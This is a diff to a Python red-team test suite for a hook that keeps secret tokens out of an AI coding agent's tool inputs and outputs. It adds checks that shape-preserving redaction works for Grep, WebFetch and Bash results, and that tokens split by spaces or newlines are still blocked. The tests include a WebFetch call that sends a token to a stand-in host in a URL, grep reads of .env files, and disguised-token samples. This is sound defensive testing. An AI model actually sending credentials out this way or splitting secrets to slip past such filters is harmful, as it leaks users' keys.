@@ -65,10 +65,28 @@ class RedTeamTests(unittest.TestCase):
         self.assertIsNotNone(self.tool('Grep', pattern='.', path='.env'))
         self.assertIsNotNone(self.tool('Grep', pattern='.', path='.', glob='.env*'))
         self.assertIsNotNone(self.tool('WebFetch', url=f'https://x.test/?k={TOKEN}', prompt='x'))
-        with contextlib.redirect_stdout(io.StringIO()) as output:
-            guard.check_output({'tool_name': 'Grep', 'tool_response': {'content': f'.env:1:T={TOKEN}'}}, False)
-        self.assertNotIn(TOKEN, output.getvalue())
-        self.assertIn('withheld', output.getvalue())
+        # Claude Code ignores a replacement whose shape differs from the tool's result, so keys and types must match.
+        grep = {'mode': 'content', 'numFiles': 1, 'filenames': ['app/settings.py'],
+                'content': f'app/settings.py:1:T={TOKEN}', 'numLines': 1}
+        fetch = {'bytes': 120, 'code': 200, 'codeText': 'OK', 'result': f'token: {TOKEN}',
+                 'durationMs': 40, 'url': 'https://x.test/'}
+        for tool, response in (('Grep', grep), ('WebFetch', fetch)):
+            with self.subTest(tool=tool), contextlib.redirect_stdout(io.StringIO()) as output:
+                guard.check_output({'tool_name': tool, 'tool_response': response}, False)
+                self.assertNotIn(TOKEN, output.getvalue())
+                result = json.loads(output.getvalue())['hookSpecificOutput']['updatedToolOutput']
+                self.assertEqual(response.keys(), result.keys())
+                self.assertEqual([type(v) for v in response.values()], [type(v) for v in result.values()])
+                self.assertIn('withheld', json.dumps(result))
+
+    def test_words_run_together_are_not_tokens(self):
+        prefix = 'gh' + chr(112) + '_'
+        self.allowed('Write', [
+            prefix + ' immediately followed by thirty six letters and digits marks a classic GitHub token',
+            'Classic tokens start with ' + prefix + '\nfollowed by base62 characters, and fine-grained ones differ',
+        ], 'content')
+        self.blocked('Write', [' '.join(TOKEN[i:i + 8] for i in range(0, len(TOKEN), 8)),
+                               '\n'.join(TOKEN[i:i + 6] for i in range(0, len(TOKEN), 6))], 'content')
 
     def test_disguised_secrets(self):
         quoted = lambda lines, end: '\n'.join(f'"{line}\\n"{end}' for line in lines)
@@ -153,6 +171,9 @@ class RedTeamTests(unittest.TestCase):
         self.assertEqual(0, post.returncode)
         self.assertNotIn(TOKEN, post.stdout)
         self.assertIn('updatedMCPToolOutput', json.loads(post.stdout)['hookSpecificOutput'])
+        bash = run('{"hook_event_name": "PostToolUse", "tool_name": "Bash", "tool_response": ' + nested + '}')
+        self.assertNotIn(TOKEN, bash.stdout)
+        self.assertIsInstance(json.loads(bash.stdout)['hookSpecificOutput']['updatedToolOutput'], dict)
         self.assertIsNone(self.tool('Read', file_path=123))
 
 
